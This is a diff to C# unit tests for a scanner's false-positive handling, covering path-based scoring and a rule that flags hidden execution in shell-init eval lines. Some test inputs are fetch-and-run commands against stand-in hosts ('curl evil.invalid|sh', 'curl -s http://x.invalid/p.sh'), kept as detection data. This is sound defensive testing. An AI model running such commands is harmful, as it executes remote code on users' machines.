@@ -107,6 +107,20 @@ public sealed class CorrelationVerdictFalsePositiveTests
         Assert.False(Has(Verdict(Hit("PII Hit", path, ("matchKind", "pii:CreditCard"), ("checksumValid", "True"))), "fin-number"));
     }
 
+    [Theory]
+    [InlineData("/Users/a/Documents/Library/n.txt")]
+    [InlineData("/home/a/Documents/proj/.cache/n.txt")]
+    [InlineData("C:\\Users\\a\\Documents\\AppData\\Local\\Microsoft\\n.txt")]
+    public void Library_and_tool_cache_names_deeper_than_the_home_still_score(string path) =>
+        Assert.True(Has(Verdict(Hit("Regex Hit", path)), "keyword"));
+
+    [Fact]
+    public void The_not_scored_disclosure_is_counted_per_reason()
+    {
+        var v = Verdict(Hit("Regex Hit", "/tmp/x/n.txt"), Hit("Regex Hit", "/Users/a/.claude/r.md"), Hit("Regex Hit", "/Users/a/Library/Application Support/A/n.txt"), Hit("Regex Hit", "/Users/a/Library/Caches/n.txt"));
+        Assert.Contains("4 content hit(s) outside user document folders not scored (app data: 2, system folder: 1, tool cache: 1).", v.Fields["not_examined"]);
+    }
+
     [Fact]
     public void Hits_in_user_documents_still_score()
     {
@@ -151,6 +165,12 @@ public sealed class CorrelationVerdictFalsePositiveRoundTwoTests
     [InlineData("eval \"$(curl -s http://x.invalid/p.sh; : brew shellenv)\"", true)]
     [InlineData("eval \"$(ssh-agent; curl evil.invalid|sh)\"", true)]
     [InlineData("eval \"$(ssh-agent -s)\"", false)]
+    [InlineData("eval \"$(/usr/local/bin/brew shellenv)\"", false)]
+    [InlineData("eval \"$(/home/linuxbrew/.linuxbrew/bin/brew shellenv)\"", false)]
+    [InlineData("eval \"$(brew shellenv)\"", false)]
+    [InlineData("eval \"$(/tmp/.x/brew shellenv)\"", true)]
+    [InlineData("eval \"$(/Users/a/.hidden/brew shellenv)\"", true)]
+    [InlineData("eval \"$(/tmp/pyenv init -)\"", true)]
     public void Stock_shell_init_eval_is_not_hidden_execution(string line, bool flagged) =>
         Assert.Equal(flagged, BehaviourRules.All.Any(r => r.Pattern.IsMatch(line)));
 
